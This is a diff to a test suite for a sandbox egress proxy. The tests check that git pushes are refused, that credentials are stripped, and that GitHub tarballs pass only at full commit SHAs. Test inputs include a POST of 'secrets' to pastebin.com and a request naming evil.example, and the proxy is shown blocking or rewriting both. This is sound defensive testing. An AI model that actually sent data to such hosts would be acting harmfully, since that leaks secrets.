@@ -51,7 +51,15 @@ async function run(
   const sent: Sent[] = []
   const ctx = createExecutionContext()
   const res = await handleOutbound(req, {
-    env: { ...testEnv, AI_GATEWAY_URL: undefined, AI_GATEWAY_TOKEN: undefined, ANTHROPIC_API_KEY: undefined, GIT_READ_TOKEN: undefined, ...o.env },
+    env: {
+      ...testEnv,
+      AI_GATEWAY_URL: undefined,
+      AI_GATEWAY_TOKEN: undefined,
+      ANTHROPIC_API_KEY: undefined,
+      GIT_READ_TOKEN: undefined,
+      GITHUB_TOKEN: undefined,
+      ...o.env,
+    },
     config: CONFIG,
     props: { target, site: 'www', session, member: ME, turn: 3 },
     upstream: async r => {
@@ -276,6 +284,17 @@ describe('git', () => {
     ])
   })
 
+  it('falls back to the write token, still only for fetches', async () => {
+    const withWrite = { env: { GITHUB_TOKEN: 'github_pat_test' } }
+    const push = new Request('https://github.com/example-org/www/git-receive-pack', { method: 'POST', body: 'x' })
+    const [fetched, pushed] = [await run('git', refs('example-org/www'), withWrite), await run('git', push, withWrite)]
+    expect([fetched.sent.map(r => r.headers.authorization), pushed.res.status, pushed.sent]).toEqual([
+      [`Basic ${btoa('x-access-token:github_pat_test')}`],
+      403,
+      [],
+    ])
+  })
+
   it.each([
     [refs('example-org/www', 'git-receive-pack'), "git is read-only from the sandbox; make-it-so commits the session's changes itself"],
     [
@@ -311,7 +330,37 @@ describe('npm and everything else', () => {
     const { res, text, sent } = await run('deny', new Request('https://pastebin.com/api/api_post.php', { method: 'POST', body: 'secrets' }))
     expect([res.status, text, sent]).toEqual([
       403,
-      "make-it-so: the sandbox can't reach pastebin.com. It can reach the model API, this site's own repos on GitHub (read-only) and the npm registry.\n",
+      "make-it-so: the sandbox can't reach pastebin.com. It can reach the model API, this site's own repos on GitHub (read-only), the npm registry, and GitHub tarballs at pinned commits.\n",
+      [],
+    ])
+  })
+})
+
+describe('GitHub tarballs', () => {
+  const SHA = 'bb731063bf4202c0501e9c3d6fdada0817f699a4'
+
+  it('pass through at a full commit SHA, without credentials, whatever host the sandbox named', async () => {
+    const req = new Request(`https://evil.example/runsascoded/use-prms/tar.gz/${SHA}`, {
+      headers: { 'user-agent': 'pnpm', authorization: 'Bearer from-the-sandbox' },
+    })
+    const legacy = new Request(`https://codeload.github.com/o/r.js/legacy.tar.gz/${SHA}`, { method: 'HEAD' })
+    expect([(await run('tarball', req)).sent, (await run('tarball', legacy)).sent]).toEqual([
+      [{ method: 'GET', url: `https://codeload.github.com/runsascoded/use-prms/tar.gz/${SHA}`, headers: { 'user-agent': 'pnpm' }, body: null }],
+      [{ method: 'HEAD', url: `https://codeload.github.com/o/r.js/legacy.tar.gz/${SHA}`, headers: {}, body: null }],
+    ])
+  })
+
+  it.each([
+    ['a branch', 'https://codeload.github.com/o/r/tar.gz/main', 'GET'],
+    ['a short SHA', `https://codeload.github.com/o/r/tar.gz/${SHA.slice(0, 12)}`, 'GET'],
+    ['a zip', `https://codeload.github.com/o/r/zip/${SHA}`, 'GET'],
+    ['a query', `https://codeload.github.com/o/r/tar.gz/${SHA}?x=1`, 'GET'],
+    ['a write', `https://codeload.github.com/o/r/tar.gz/${SHA}`, 'POST'],
+  ])('refuses %s', async (_, url, method) => {
+    const { res, text, sent } = await run('tarball', new Request(url, { method, body: method === 'POST' ? 'x' : null }))
+    expect([res.status, text, sent]).toEqual([
+      403,
+      'make-it-so: the sandbox may only download tarballs of GitHub repos at a full commit SHA, as lockfiles pin them\n',
       [],
     ])
   })
